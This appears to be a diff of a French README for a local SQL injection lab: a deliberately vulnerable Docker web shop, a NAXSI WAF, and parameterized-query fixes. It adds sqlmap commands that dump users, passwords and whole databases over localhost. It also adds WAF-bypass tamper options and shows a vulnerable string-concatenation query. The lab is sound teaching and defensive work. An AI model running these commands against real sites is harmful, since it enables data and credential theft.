@@ -27,30 +27,119 @@ docker compose up --build -d     # db + webapp + waf (1re fois : compile NAXSI, 
 
 Les dépendances (`sqlmap`, `requests`) sont dans `pyproject.toml`.
 
-```bash
-# 1) En direct — sqlmap trouve l'injection
-uv run sqlmap -u "http://localhost:5000/product?id=1" --batch --dbms=mysql
+> Pour que l'injection réussisse, le site doit être en mode vulnérable
+> (`VULNERABLE=1 docker compose up -d --build webapp`) et visé sur le **port
+> 5000** (sans WAF). Le **port 8080** (derrière NAXSI) sert à vérifier l'échec.
 
-# 2) Énumérer puis dumper la table des utilisateurs
-uv run sqlmap -u "http://localhost:5000/product?id=1" --batch --dbms=mysql --dbs
+### Dump via le port 5000 (direct, sans WAF) — réussit
+
+```bash
+# 0) repasser le site en version vulnérable
+VULNERABLE=1 docker compose up -d --build webapp
+
+# 1) confirmer l'injection (--flush-session = ignore le cache après un changement de mode)
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch --flush-session
+
+# 2) lister les bases
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch --dbs
+
+# 3) lister les tables de la base shop
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch -D shop --tables
+
+# 4) lister les colonnes de la table users
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch -D shop -T users --columns
+
+# 5) DUMP de la table users (comptes + mots de passe)
 uv run sqlmap -u "http://localhost:5000/product?id=1" --batch -D shop -T users --dump
 
-# 3) Le formulaire de login (POST) est aussi injectable
-uv run sqlmap -u "http://localhost:5000/login" --data="user=alice&pass=x" --batch
+# 6) DUMP de toute la base shop
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch -D shop --dump
 
-# 4) Via le WAF — sqlmap détecte NAXSI et n'y arrive plus
-uv run sqlmap -u "http://localhost:8080/product?id=1" --batch
+# 7) tout dumper (toutes les bases accessibles)
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch --dump-all
 
-# 5) Tentative de contournement (NAXSI tient quand même par défaut)
-uv run sqlmap -u "http://localhost:8080/product?id=1" --batch \
-  --tamper=space2comment,charencode --random-agent --level=3 --risk=2
+# Le formulaire de login (POST) est aussi injectable
+uv run sqlmap -u "http://localhost:5000/login" --data="user=alice&pass=x" \
+  --batch -D shop -T users --dump
 ```
 
-Résultat observé : en direct sqlmap sort les 3 comptes (`alice`, `bob`, `admin`
-avec mots de passe en clair) ; via le WAF il affiche
-*« target is protected by some kind of WAF/IPS »* et toutes les 403.
+Résultat : sqlmap sort les 3 comptes (`alice`, `bob`, `admin` avec mots de passe
+en clair). Les CSV sont écrits dans
+`~/.local/share/sqlmap/output/localhost/dump/`.
+
+### Les mêmes commandes via le port 8080 (derrière NAXSI) — échouent
+
+Rejoue exactement les commandes de dump, mais sur le port 8080 :
+
+```bash
+uv run sqlmap -u "http://localhost:8080/product?id=1" --batch --flush-session --dbs
+uv run sqlmap -u "http://localhost:8080/product?id=1" --batch -D shop -T users --dump
+
+# même avec des tamper scripts et un user-agent aléatoire, NAXSI tient
+uv run sqlmap -u "http://localhost:8080/product?id=1" --batch --flush-session \
+  --tamper=space2comment,charencode --random-agent --level=3 --risk=2 \
+  -D shop -T users --dump
+```
+
+Résultat : sqlmap affiche *« target is protected by some kind of WAF/IPS »*,
+toutes les requêtes repartent en **403**, et il conclut *« all tested parameters
+do not appear to be injectable »*. Aucune donnée n'est extraite.
+
+### Avec le site corrigé (`VULNERABLE=0`, défaut) — échoue partout
+
+```bash
+docker compose up -d --build webapp     # remet le code corrigé
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch --flush-session --dump
+```
+
+Même en direct sur le port 5000, sqlmap ne trouve plus rien : les requêtes
+paramétrées suppriment la faille à la source.
+
+### Options utiles
+
+| Option | Effet |
+|---|---|
+| `--flush-session` | ignore le cache (indispensable après un changement de mode) |
+| `--dbms=mysql` | saute la détection du SGBD (plus rapide) |
+| `-C username,password` | ne dumper que ces colonnes |
+| `--current-db` / `--current-user` | base / utilisateur courants |
+| `--threads=4` | parallélise l'extraction |
+| `--tamper=...` `--random-agent` | tentent de contourner un WAF |
+
+## Deux modes : vulnérable / corrigé
+
+Le site a un interrupteur `VULNERABLE` (dans `docker-compose.yml`) :
+
+| `VULNERABLE` | Code SQL | sqlmap sur :5000 |
+|---|---|---|
+| `0` (défaut) | requêtes **paramétrées** | échoue |
+| `1` | concaténation de chaînes | réussit (dumpe la base) |
+
+```bash
+# Revenir à la version vulnérable pour la démo sqlmap / WAF :
+VULNERABLE=1 docker compose up -d --build webapp
+# Puis revenir à la version corrigée :
+docker compose up -d --build webapp        # VULNERABLE=0 du compose
+```
+
+Le vrai correctif est **dans le code**, pas dans le WAF :
+
+```python
+# AVANT (vulnérable) — l'entrée utilisateur devient du code SQL
+sql = "SELECT id, name, price FROM products WHERE id = " + pid
+
+# APRÈS (corrigé) — %s est un paramètre lié, jamais interprété comme du SQL
+cur.execute("SELECT id, name, price FROM products WHERE id = %s", (pid_int,))
+```
+
+Avec les requêtes paramétrées, le pilote envoie la requête et les données
+séparément : `0 OR 1=1` ou `' UNION SELECT ...` est traité comme une *valeur*,
+pas comme de la structure SQL. Le WAF (NAXSI) reste une défense en profondeur
+utile, mais il ne remplace pas ce correctif.
 
 ## Points injectables
+
+En mode `VULNERABLE=1` :
 
 | Endpoint | Paramètre | Requête vulnérable |
 |---|---|---|
